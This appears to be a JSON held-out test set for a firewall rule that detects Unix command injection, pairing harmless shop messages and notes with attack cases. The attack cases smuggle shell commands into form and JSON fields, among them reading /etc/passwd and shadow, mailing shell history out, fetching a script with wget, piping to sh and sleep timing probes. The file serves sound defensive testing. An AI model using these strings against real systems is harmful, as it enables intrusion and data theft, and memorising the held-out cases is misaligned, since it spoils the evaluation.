@@ -1,0 +1,436 @@
+{
+  "schema_version": 1,
+  "description": "Held-out set for ordinary lower-case words behind a semicolon or ampersand in a plain sentence, and for the word time, which the Unix command rule 932235 reads as commands. Self-authored and synthetic. Benign cases (expect=allow) are messages, shop texts and notes. Attack cases (expect=block) run a command in the same position, also with an ordinary word such as the as its first argument, and beside or behind such sentences. Templates {{url:TEXT}} are percent-encoded by tests/efficacy.py. Recorded before the fix; never tune against these cases, add new ones instead.",
+  "cases": [
+    {
+      "id": "atk-service-stop",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:parts & service ssh stop}}"
+    },
+    {
+      "id": "atk-service-option",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:parts & service --status-all}}"
+    },
+    {
+      "id": "atk-find-the-directory",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:hello; find the etc}}"
+    },
+    {
+      "id": "atk-find-path",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:hello; find the /etc -name shadow}}"
+    },
+    {
+      "id": "atk-head-the-file",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:hello; head the passwd}}"
+    },
+    {
+      "id": "atk-tail-the-file",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:hello & tail the passwd}}"
+    },
+    {
+      "id": "atk-install-the-file",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:hello; install the shell uploads}}"
+    },
+    {
+      "id": "atk-sort-path",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:hello; sort /etc/passwd}}"
+    },
+    {
+      "id": "atk-sort-output",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:hello; sort the list -o index}}"
+    },
+    {
+      "id": "atk-sort-quoted-option",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:hello; sort the list '-o' index}}"
+    },
+    {
+      "id": "atk-split-option",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:hello; split the list --filter=id}}"
+    },
+    {
+      "id": "atk-paste-input",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:hello; paste the text < /etc/passwd}}"
+    },
+    {
+      "id": "atk-join-output",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:hello; join the club > index.php}}"
+    },
+    {
+      "id": "atk-make-variable",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:hello; make sure SHELL=$(id)}}"
+    },
+    {
+      "id": "atk-make-backtick",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:hello; make sure `id`}}"
+    },
+    {
+      "id": "atk-nice-command",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:hello; nice id}}"
+    },
+    {
+      "id": "atk-time-command",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:hello; time cat /etc/passwd}}"
+    },
+    {
+      "id": "atk-time-behind-sentence",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:Last time it took five days; time cat /etc/passwd}}"
+    },
+    {
+      "id": "atk-behind-clause",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:We tried twice; make sure the door is open; cat /etc/passwd}}"
+    },
+    {
+      "id": "atk-behind-clause-pipe",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:Sales & service for bikes | sh}}"
+    },
+    {
+      "id": "atk-behind-clause-line",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:Cut & paste the text into the box.\nwget example.com/a.sh}}"
+    },
+    {
+      "id": "atk-between-clauses",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:Sales & service for bikes & curl example.com & make sure it works}}"
+    },
+    {
+      "id": "atk-pipe-mail",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:hello; history | mail a@example.com}}"
+    },
+    {
+      "id": "atk-sleep",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:hello; sleep 10}}"
+    },
+    {
+      "id": "atk-json-service",
+      "expect": "block",
+      "method": "POST",
+      "path": "/api/tickets",
+      "headers": {
+        "Content-Type": "application/json"
+      },
+      "body": "{\"subject\": \"Order 7\", \"text\": \"parts & service apache2 restart\"}"
+    },
+    {
+      "id": "atk-json-make",
+      "expect": "block",
+      "method": "POST",
+      "path": "/api/tickets",
+      "headers": {
+        "Content-Type": "application/json"
+      },
+      "body": "{\"subject\": \"Order 7\", \"text\": \"We tried twice; make -f /tmp/m sure\"}"
+    },
+    {
+      "id": "ben-shop-service",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:New tyres, brakes & service for all brands. No appointment needed.}}"
+    },
+    {
+      "id": "ben-paste",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:I tried to copy & paste the code from your mail, but the page says it is not valid.}}"
+    },
+    {
+      "id": "ben-make-sure",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:The parcel is on its way; make sure someone is at home on Friday.}}"
+    },
+    {
+      "id": "ben-look-for",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:The entrance is in the yard; look for the green door.}}"
+    },
+    {
+      "id": "ben-last-time",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:Last time the driver left it with a neighbour.\r\n\r\nPlease look into it and call me back.}}"
+    },
+    {
+      "id": "ben-second-time",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:This is the second time the heating fails. We need an answer today.\r\nFind attached two pictures.}}"
+    },
+    {
+      "id": "ben-fold",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:Wash & fold, ready the next day. Pick-up and delivery on request.}}"
+    },
+    {
+      "id": "ben-join",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:Bring a friend & join us on Saturday! Free entry until 8 pm.}}"
+    },
+    {
+      "id": "ben-sleep",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:The room was clean; sleep was impossible because of the bar next door.}}"
+    },
+    {
+      "id": "ben-split",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:One pizza is enough for four; split it with the others.}}"
+    },
+    {
+      "id": "ben-sort",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:Please count & sort the returned bottles before Monday.}}"
+    },
+    {
+      "id": "ben-cut",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:Oak boards, planed; cut to size at no extra cost.}}"
+    },
+    {
+      "id": "ben-mount",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:We deliver & mount your new kitchen lamp.}}"
+    },
+    {
+      "id": "ben-find-out",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:Come by & find out more about our courses.}}"
+    },
+    {
+      "id": "ben-mail-me",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "ref=7&message={{url:I am not at home this week; mail me the invoice please.}}"
+    },
+    {
+      "id": "ben-json-ticket",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/api/tickets",
+      "headers": {
+        "Content-Type": "application/json"
+      },
+      "body": "{\"subject\": \"Printer on floor 2\", \"text\": \"Paper jam again; nice to have a second printer nearby, but please repair & service this one first.\"}"
+    },
+    {
+      "id": "ben-json-note",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/api/tickets",
+      "headers": {
+        "Content-Type": "application/json"
+      },
+      "body": "{\"subject\": \"Site visit\", \"text\": \"Bring gloves; make sure the ladder is in the van. We meet at 7.\"}"
+    }
+  ]
+}
